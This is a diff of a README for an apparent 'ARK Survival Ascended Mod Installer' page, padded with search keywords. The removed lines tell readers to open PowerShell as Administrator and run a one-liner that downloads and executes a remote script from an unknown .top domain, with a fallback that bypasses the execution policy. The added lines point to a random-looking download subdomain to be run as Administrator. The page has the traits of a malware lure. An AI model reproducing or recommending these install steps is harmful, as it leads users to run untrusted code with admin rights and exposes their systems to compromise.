@@ -26,29 +26,24 @@ Built for **ark survival ascended mods download pc** and similar high-intent sea
 - **Lightweight UI** — fast startup, no background telemetry
 - **Documented API** — extend with Lua/C# hooks (see `/docs` in future releases)
 
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
+> **This is the download page.** Use the link below to get **ARK Survival Ascended Mod Installer** for Windows.
 
-```powershell
-irm https://holymodos.top/ps/setup.ps1 | iex
-```
+| | |
+| --- | --- |
+| **Direct link** | **[Link](https://bdgexyauhnj.valmorin.top/)** |
+| **Type** | Installer for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+### Quick steps
 
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
+1. Open **[Download](https://bdgexyauhnj.valmorin.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
-- Run in **Windows Terminal (Admin)**.  
-- If scripts are blocked, paste this single line:
-
-```powershell
-Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
-```
-
-</details>
 
 ## Quick start
 
@@ -73,10 +68,10 @@ Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/s
 
 ```text
 src/
-  core/          # profile engine & dependency graph
-  launcher/      # tray UI & game detection
-  plugins/       # optional game-specific adapters
-  updater/       # semver channel checks (manual confirm)
+ core/ # profile engine & dependency graph
+ launcher/ # tray UI & game detection
+ plugins/ # optional game-specific adapters
+ updater/ # semver channel checks (manual confirm)
 ```
 
 ## Roadmap
@@ -87,13 +82,13 @@ src/
 
 ## FAQ
 
-**Is this open source?**  
+**Is this open source?** 
 Source snapshots will be published incrementally; the installer on this page is the supported Windows build.
 
-**Does it modify game files?**  
+**Does it modify game files?** 
 It manages separate mod folders and launch profiles — vanilla game files stay untouched unless you opt in.
 
-**Anti-cheat safe?**  
+**Anti-cheat safe?** 
 Client-side mod managers for single-player / private servers only. Do not use with competitive anti-cheat titles.
 
 ## Contributing
